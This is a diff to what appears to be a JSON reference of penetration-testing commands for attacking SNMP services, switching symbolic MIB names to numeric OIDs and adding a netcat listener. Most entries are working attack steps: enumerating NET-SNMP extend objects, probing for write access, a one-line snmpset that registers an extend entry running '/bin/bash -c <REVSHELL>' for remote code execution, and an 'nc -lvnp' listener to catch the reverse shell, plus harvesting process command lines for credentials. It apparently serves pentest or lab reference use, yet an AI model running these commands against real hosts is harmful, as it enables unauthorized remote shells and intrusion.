@@ -5680,11 +5680,11 @@
   ],
   "commands": [
    {
-    "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP NET-SNMP-EXTEND-MIB::nsExtendObjects",
+    "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.4.1.8072.1.3.2",
     "explanation": "List any commands the daemon is already configured to run. Sometimes the box hands you this with no write needed"
    },
    {
-    "cmd": "snmpset -v2c -c '<COMMUNITY>' $IP nsExtendStatus.\\\"x\\\" i 6",
+    "cmd": "snmpset -v2c -c '<COMMUNITY>' $IP 1.3.6.1.4.1.8072.1.3.2.2.1.21.1.120 i 6",
     "explanation": "Probe for write access with a harmless delete of a non-existent entry. noSuchName means read-only"
    },
    {
@@ -5696,7 +5696,7 @@
     "explanation": "Running process names, which name the software to attack and sometimes show credentials in a command line"
    },
    {
-    "cmd": "snmpset -m +NET-SNMP-EXTEND-MIB -v 2c -c '<COMMUNITY>' $IP 'nsExtendStatus.\"cmd\"' = createAndGo 'nsExtendCommand.\"cmd\"' = /bin/bash 'nsExtendArgs.\"cmd\"' = '-c <REVSHELL>'",
+    "cmd": "snmpset -v2c -c '<COMMUNITY>' $IP 1.3.6.1.4.1.8072.1.3.2.2.1.2.3.99.109.100 s /bin/bash 1.3.6.1.4.1.8072.1.3.2.2.1.3.3.99.109.100 s '-c <REVSHELL>' 1.3.6.1.4.1.8072.1.3.2.2.1.21.3.99.109.100 i 4",
     "explanation": "The write-community RCE in one statement: register an extend entry whose command is your payload"
    },
    {
@@ -5710,6 +5710,10 @@
    {
     "cmd": "snmpwalk -v2c -c '<COMMUNITY>' $IP 1.3.6.1.2.1.25.6.3.1.2",
     "explanation": "Installed software, which names the version-specific exploit worth looking up"
+   },
+   {
+    "cmd": "rlwrap nc -lvnp <SNMP_PORT>",
+    "explanation": "On Kali: start this listener before reading the extend output to trigger the callback."
    }
   ],
   "expected": "snmpwalk prints OID = TYPE: value lines, or Timeout: No Response when the community is wrong. A read-only snmpset prints Error in packet. Reason: noSuchName or notWritable; a writable one returns the OID you set.",
